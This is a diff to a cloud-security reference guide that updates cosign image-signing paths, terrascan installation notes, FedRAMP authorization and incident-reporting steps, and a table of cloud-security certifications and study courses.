 notation sign --plugin com.amazonaws.signer.notation.plugin \
   --id arn:aws:signer:us-east-1:123:signing-profiles/my-profile \
@@ -2499,14 +2499,14 @@ Cosign (sigstore) for image signing:
 # Generate key pair
 cosign generate-key-pair
 
-# Sign image
-cosign sign --key cosign.key gcr.io/my-project/my-image:tag
+# Sign image (use Artifact Registry paths; Container Registry gcr.io shut down 18 Mar 2025)
+cosign sign --key cosign.key us-docker.pkg.dev/my-project/my-repo/my-image:tag
 
 # Verify signature
-cosign verify --key cosign.pub gcr.io/my-project/my-image:tag
+cosign verify --key cosign.pub us-docker.pkg.dev/my-project/my-repo/my-image:tag
 
 # Keyless signing (GitHub Actions: uses OIDC)
-cosign sign --identity-token=$(cat /tmp/oidc-token) gcr.io/my-project/my-image:tag
+cosign sign --identity-token=$(cat /tmp/oidc-token) us-docker.pkg.dev/my-project/my-repo/my-image:tag
 ```
 
 ---
@@ -2544,9 +2544,9 @@ cfn_nag_scan --input-path template.yaml
 cfn_nag_scan --input-path ./templates/ --template-pattern '*.yaml'
 ```
 
-terrascan (Accurics):
+terrascan (Tenable; repository archived Nov 20, 2025 and no longer maintained -- prefer Checkov/Trivy for new work):
 ```bash
-pip install terrascan
+brew install terrascan                     # also: release binary, or `docker run tenable/terrascan` (no pip package)
 terrascan scan -t aws -i terraform         # AWS Terraform
 terrascan scan -t azure -i arm            # Azure ARM
 terrascan scan -t gcp -i terraform        # GCP Terraform
@@ -2569,11 +2569,11 @@ trivy k8s --report summary cluster        # Live Kubernetes cluster
 #### FedRAMP (Federal Risk and Authorization Management Program)
 
 Authorization process (ATO, Authority to Operate):
-1. Initiation: Select impact level (Low/Moderate/High), choose authorization path (Agency ATO or JAB P-ATO)
+1. Initiation: Select impact level (Low/Moderate/High) and an authorization path. FedRAMP's current options are a 20x certification (Classes A, B and C are available; Class D is due by August 2027) and the legacy Rev5 path, which needs an agency sponsor and closes to new certifications on 11 June 2027. The former JAB Provisional-ATO ended in the 2024 modernization (OMB M-24-15); agency and FedRAMP program authorizations replaced it
 2. Documentation: System Security Plan (SSP): 300+ controls based on NIST SP 800-53
 3. Assessment: 3PAO (Third-Party Assessment Organization) performs independent security assessment
 4. Authorization: Authorizing Official (AO) reviews Package (SSP + SAR + POA&M) and grants ATO
-5. ConMon (Continuous Monitoring): Monthly vulnerability scans, annual assessments, incident reporting within 1 hour (High) / 1 day (Moderate/Low)
+5. ConMon (Continuous Monitoring): Monthly vulnerability scans, annual assessments, and prompt incident reporting to FedRAMP (the initial-report window depends on both the system's Certification class and the incident's PAIN rating, ranging from 0.25 hours for Class D at PAIN-3 to PAIN-5 up to 1 business day for the lowest PAIN ratings at Classes A, B and C; see FedRAMP's incident evaluation and communication rules, CR26.v33)
 
 Key requirements: FIPS 140-2 validated encryption, MFA for privileged users, PIV/CAC for federal users (High), FedRAMP-authorized third-party services only, US-only data residency.
 
@@ -2637,19 +2637,19 @@ Customer-owned always: Data classification, identity management, application sec
 
 | Certification | Issuer | Focus | Prerequisites |
 |---|---|---|---|
-| AWS Certified Security: Specialty (SCS-C02) | AWS | AWS security services, incident response, logging, infrastructure security, data protection, identity | AWS experience; AWS SAA or SAP recommended |
-| Google Professional Cloud Security Engineer (PCSE) | Google | GCP IAM, VPC security, compliance, data protection, logging | GCP Associate Cloud Engineer recommended |
-| AZ-500: Microsoft Azure Security Technologies | Microsoft | Entra ID, Azure Security Center, network security, data security | AZ-104 recommended |
-| CCSP (Certified Cloud Security Professional) | (ISC)² | Vendor-neutral cloud security architecture, design, operations, legal compliance | 5 years IT exp. including 3 in infosec + 1 in cloud |
-| CCSK (Certificate of Cloud Security Knowledge) | CSA | CSA Guidance, ENISA cloud computing, CCM | No prerequisites (exam only) |
-| AWS Certified Solutions Architect: Professional (SAP-C02) | AWS | Broad AWS architecture; valuable for security context | AWS SAA |
-| CompTIA Cloud+ | CompTIA | Vendor-neutral cloud infrastructure and security | CompTIA Network+ recommended |
+| AWS Certified Security: Specialty (SCS-C03) | AWS | AWS security services, incident response, logging, infrastructure security, data protection, identity | No formal prerequisite; AWS's exam guide recommends the equivalent of 3-5 years of experience securing cloud solutions |
+| Google Professional Cloud Security Engineer (PCSE) | Google | GCP IAM, VPC security, compliance, data protection, logging | None required; Google recommends 3+ years industry experience including 1+ year on Google Cloud |
+| Microsoft Certified: Cloud and AI Security Engineer Associate (exam SC-500) | Microsoft | Entra ID, Microsoft Defender for Cloud, network and data security, securing AI solutions | No prerequisite certification; Microsoft expects practical Azure and hybrid administration experience, strong Entra ID knowledge, and Microsoft 365 administration familiarity. SC-500 replaced AZ-500 (Azure Security Engineer Associate), retired 31 Aug 2026 |
+| CCSP (Certified Cloud Security Professional) | (ISC)² | Vendor-neutral cloud security architecture, design, operations, legal compliance | 5 years cumulative full-time IT experience: 3 in cybersecurity and 1 in one or more of the six CCSP domains |
+| CCSK v5 (Certificate of Cloud Security Knowledge) | CSA | CSA Security Guidance v5 (12 domains) | No prerequisites (exam only) |
+| AWS Certified Solutions Architect: Professional (SAP-C03) | AWS | Broad AWS architecture; valuable for security context | No formal prerequisite; AWS recommends 2+ years of AWS design experience |
+| CompTIA Cloud+ (CV0-004) | CompTIA | Vendor-neutral cloud infrastructure and security | 2-3 years as a systems administrator or cloud engineer recommended |
 
 Study resources:
 - AWS: re:Invent security talks (YouTube), AWS Security Blog, AWS workshops (workshops.aws)
 - Azure: Microsoft Learn, SC-100/SC-200/SC-300 content
 - GCP: Google Cloud Skills Boost, Security Engineer learning path
-- General: SANS FOR509 (Cloud Forensics), SEC510 (Cloud Security Controls)
+- General: SANS FOR509 (Enterprise Cloud Forensics and Incident Response), SEC510 (Cloud Security Engineering and Controls)
 
 ---
 
@@ -2687,4 +2687,4 @@ Curated cloud security tooling, offensive frameworks, hands-on labs, and vendor 
 
 ---
 
-*Last updated: 2026-05-06 | Maintained by TeamStarWolf | For professional cybersecurity reference use*
+*Last updated: 2026-12-02 | Maintained by TeamStarWolf | For professional cybersecurity reference use*
